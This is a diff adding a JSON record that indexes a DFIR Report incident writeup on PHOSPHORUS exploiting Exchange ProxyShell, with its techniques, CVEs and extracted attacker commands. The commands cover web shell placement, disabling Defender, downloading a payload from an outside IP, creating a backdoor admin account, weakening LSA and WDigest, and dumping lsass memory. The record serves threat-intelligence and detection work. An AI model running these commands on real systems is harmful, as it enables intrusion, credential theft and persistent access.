@@ -1,0 +1,151 @@
+{
+ "id": "2022-03-21-dfir-report-phosphorus-automates-initial-access-using-proxyshell",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "PHOSPHORUS Automates Initial Access Using ProxyShell",
+ "url": "https://thedfirreport.com/2022/03/21/phosphorus-automates-initial-access-using-proxyshell/",
+ "published": "2022-03-21",
+ "summary": "In December 2021, we observed an adversary exploiting the Microsoft Exchange ProxyShell vulnerabilities to gain initial access and execute code via multiple web shells. The overlap of activities and tasks was remarkably similar to that observed in our previous report, “Exchange Exploit Leads to Domain Wide Ransomware“. In this intrusion, we observed the initial exploitation […]",
+ "techniques": [
+  "T1190",
+  "T1003",
+  "T1098",
+  "T1078",
+  "T1105",
+  "T1036.005",
+  "T1543.003",
+  "T1505.003",
+  "T1082",
+  "T1016",
+  "T1033",
+  "T1059.003"
+ ],
+ "cves": [
+  "CVE-2021-34473",
+  "CVE-2021-34523",
+  "CVE-2021-31207"
+ ],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Yara",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "New-ManagementRoleAssignment -Role \"Mailbox Import Export\" -User \"administrator@<REDACTED>\"",
+   "truncated": true,
+   "section": "Initial Access"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "New-MailboxExportRequest -Mailbox \"administrator@<REDACTED>\" -FilePath \"\\\\localhost\\C$\\Program Files\\Microsoft\\Exchange Server\\V15\\FrontEnd\\HttpProxy\\ecp\\auth\\aspx_wkggiyvttmu.aspx\" -IncludeFolders (\"#Drafts#\") -ContentFilter \"Subject -eq 'aspx_wkggiyvttmu'\"",
+   "truncated": true,
+   "section": "Initial Access"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Remove-MailboxExportRequest -Confirm \"False\" -Force \"True\" -Identity \"77a883a7-470c-471c-a193-f4c54f263fde\"",
+   "section": "Initial Access"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "New-MailboxExportRequest -Mailbox \"administrator@<REDACTED>\" -FilePath \"\\\\localhost\\c$\\inetpub\\wwwroot\\aspnet_client\\system_web\\aspx_dyukbdcxjfi.aspx\" -IncludeFolders (\"#Drafts#\") -ContentFilter \"Subject -eq 'aspx_dyukbdcxjfi'\"",
+   "truncated": true,
+   "section": "Initial Access"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks.exe /Create /F /XML C:\\windows\\temp\\Wininet.xml /tn '\\Microsoft\\Windows\\Maintenance\\Wininet'",
+   "program": "schtasks.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks.exe /Run /tn '\\Microsoft\\Windows\\Maintenance\\Wininet'",
+   "program": "schtasks.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "try {Set-MpPreference -DisableBehaviorMonitoring 1 -AsJob; Set-MpPreference -SevereThreatDefaultAction Allow -AsJob; Set-MpPreference -DisableRealtimeMonitoring 1 -AsJob; Add-MpPreference -ExclusionPath 'C:\\Windows' -Force -AsJob} catch {}",
+   "section": "Execution"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Start-Process powershell.exe {$file='c:\\windows\\dllhost.exe'; Invoke-WebRequest -Uri 'http://148.251.71.182/update.tmp' -OutFile $file}",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe /c net user /add DefaultAccount P@ssw0rd123412; net user DefaultAccount /active:yes; net user DefaultAccount P@ssw0rd12341234; net localgroup Administrators /add DefaultAccount; net localgroup 'Remote Desktop Users' /add DefaultAccount",
+   "program": "powershell.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks.exe /Create /F /XML %wintmp%\\Wininet.xml /tn '\\Microsoft\\Windows\\Maintenance\\Wininet'",
+   "program": "schtasks.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"netsh\" advfirewall firewall add rule name=\"Terminal Server\" dir=in action=allow protocol=TCP localport=3389",
+   "program": "netsh.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"net\" start TermService",
+   "program": "net.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"reg\" add HKLM\\SYSTEM\\CurrentControlSet\\Control\\SecurityProviders\\WDigest /v UseLogonCredential /t REG_DWORD /d 1 /f",
+   "program": "reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"reg\" add HKLM\\SYSTEM\\CurrentControlSet\\Control\\LSA /v RunAsPPL /t REG_DWORD /d 0 /f",
+   "program": "reg.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"powershell.exe\" /c Remove-Item -Path C:\\windows\\temp\\ssasl.pmd -Force -ErrorAction Ignore; rundll32.exe C:\\windows\\System32\\comsvcs.dll, MiniDump (Get-Process lsass).id C:\\windows\\temp\\ssasl.pmd full | out-host; Compress-Archive C:\\windows\\temp\\ssasl.pmd C:\\windows\\temp\\ssasl.zip",
+   "program": "powershell.exe",
+   "section": "Credential Access"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-WMIObject Win32_NTDomain | findstr DomainController",
+   "section": "Discovery"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Add-PSSnapin Microsoft.Exchange.Management.PowerShell.SnapIn; Get-Recipient | Select Name -ExpandProperty EmailAddresses -first 1 | Select SmtpAddress | ft -hidetableheaders\"",
+   "section": "Discovery"
+  }
+ ]
+}
